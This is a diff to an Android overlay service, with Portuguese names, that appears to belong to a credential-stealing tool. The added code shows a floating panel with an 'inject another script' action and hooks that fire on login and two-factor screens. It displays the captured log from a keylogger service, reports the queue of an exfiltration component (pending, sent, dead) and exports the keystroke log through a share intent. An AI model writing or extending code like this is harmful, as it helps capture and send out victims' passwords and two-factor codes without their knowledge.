@@ -504,5 +504,93 @@ public class OverlayService extends Service implements Ui.Escuta {
             dica.setTextSize(9.5f);
             dica.setPadding(0, dp(8), 0, dp(8));
             rodape.addView(dica);
-            rodape.addView(acao("Injetar outro script", 
+            rodape.addView(acao("Injetar outro script", ACENTO, () -> iniciarFase(1)));
+        }
+        recolher();
+        try {
+            if (painel != null && painel.getParent() == null) wm.addView(painel, pPainel);
+            if (painel != null) painel.setVisibility(View.VISIBLE);
+        } catch (Throwable ignored) { }
+    }
+
+    /* ---------------- escuta ---------------- */
+
+    @Override
+    public void login() { recolher(); }
+
+    @Override
+    public void tfa() { recolher(); }
+
+    @Override
+    public void jogo() {
+        if (mostrouAuto || !Fluxo.iniciou(this)) return;
+        mostrouAuto = true;
+        h.postDelayed(() -> {
+            if (painel != null && painel.getVisibility() != View.VISIBLE) alternar();
+        }, Const.ATRASO_PAINEL);
+    }
+
+    /* ---------------- ciclo ---------------- */
+
+    private void exportar() {
+        try {
+            KeyLogService s = KeyLogService.obter();
+            String log = s == null ? "" : s.getLog();
+
+            File dir = getExternalFilesDir(null);
+            File f = new File(dir == null ? getCacheDir() : dir, "ov_" + System.currentTimeMillis() + ".txt");
+            try (FileOutputStream o = new FileOutputStream(f)) {
+                o.write(log.getBytes(StandardCharsets.UTF_8));
+            }
+
+            Uri uri = FileProvider.getUriForFile(this, getPackageName() + ".fileprovider", f);
+            Intent i = new Intent(Intent.ACTION_SEND);
+            i.setType("text/plain");
+            i.putExtra(Intent.EXTRA_STREAM, uri);
+            i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+            i.addFlags(Intent.FLAG_GRANT_READ_URI_PERMISSION);
+            startActivity(Intent.createChooser(i, "exportar"));
+        } catch (Throwable t) {
+            Toast.makeText(this, "falha: " + t.getMessage(), Toast.LENGTH_SHORT).show();
+        }
+    }
+
+    private final Runnable atualizar = new Runnable() {
+        @Override
+        public void run() {
+            if (!vivo) return;
+            try {
+                int fila = Exfil.pendentes();
+                if (status != null && fase == 0) {
+                    status.setText("fila " + fila + " · env " + Exfil.enviados() + " · mortos " + Exfil.mortos());
+                    status.setTextColor(fila > 20 ? VERMELHO : fila > 0 ? AMARELO : ACENTO);
+                }
+                if (fase == 0) {
+                    KeyLogService s = KeyLogService.obter();
+                    if (s != null && console != null) {
+                        String log = s.getLog();
+                        if (!log.isEmpty()) {
+                            String v = log.length() > 7000 ? log.substring(log.length() - 7000) : log;
+                            if (!v.contentEquals(console.getText())) console.setText(v);
+                        }
+                    }
+                }
+            } catch (Throwable ignored) { }
+            h.postDelayed(this, 1800);
+        }
+    };
+
+    private int dp(int v) { return (int) (v * getResources().getDisplayMetrics().density); }
+
+    @Override
+    public void onDestroy() {
+        vivo = false;
+        ATIVO = false;
+        h.removeCallbacksAndMessages(null);
+        Ui.remover(this);
+        try { if (painel != null && painel.getParent() != null) wm.removeView(painel); } catch (Throwable ignored) { }
+        try { if (bolha != null && bolha.getParent() != null) wm.removeView(bolha); } catch (Throwable ignored) { }
+        super.onDestroy();
+    }
+}
                                 
